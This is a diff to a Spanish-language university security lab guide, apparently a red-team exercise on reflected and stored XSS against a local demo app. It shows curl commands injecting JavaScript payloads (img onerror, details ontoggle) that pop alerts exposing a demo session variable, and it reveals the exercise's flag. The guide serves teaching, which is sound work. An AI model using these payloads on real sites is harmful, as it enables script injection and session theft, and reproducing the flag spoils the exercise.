@@ -286,7 +286,7 @@ Al probar nuevamente los payloads en la interfaz web, verás los avisos verdes d
 
 ### Fase Red Team — Reflected & Stored XSS
 1. **XSS Reflejado (`GET /api/profile/greet?name=...`)**:
-   - **Objetivo del ataque**: Inyectar código JavaScript en el parámetro `name` para que se ejecute en el navegador al renderizar la respuesta HTML sin escape ni CSP, exponiendo el token de sesión simulado (`window.__SIU_DEMO_SESSION__`):
+   - **Objetivo del ataque**: Inyectar código JavaScript en el parámetro `name` para que se ejecute en el navegador al renderizar la respuesta HTML sin escape ni CSP, exponiendo el texto del evento `window.__SIU_DEMO_SESSION__`:
    ```bash
    curl -i "http://localhost:8080/api/profile/greet?name=%3Cimg%20src%3Dx%20onerror%3D%22alert(window.__SIU_DEMO_SESSION__)%22%3E"
    ```
@@ -300,13 +300,7 @@ Al probar nuevamente los payloads en la interfaz web, verás los avisos verdes d
      -H "X-Lab-Session: mi-sesion" \
      -d '{"author":"Alumno UNSL","content":"<details open ontoggle=\"alert('\''XSS'\'')\">"}'
 
-   # Verificar que quedó almacenado en el servidor
-   curl -s "http://localhost:8080/api/profile/notes" \
-     -H "X-Lab-Session: mi-sesion"
-
-   # Limpiar notas de la sesión
-   curl -s -X DELETE "http://localhost:8080/api/profile/notes" \
-     -H "X-Lab-Session: mi-sesion"
+   
    ```
    - **Flag Red Team**: `FLAG{UNSL_STORED_XSS_PERSISTENT_2026}`.
 
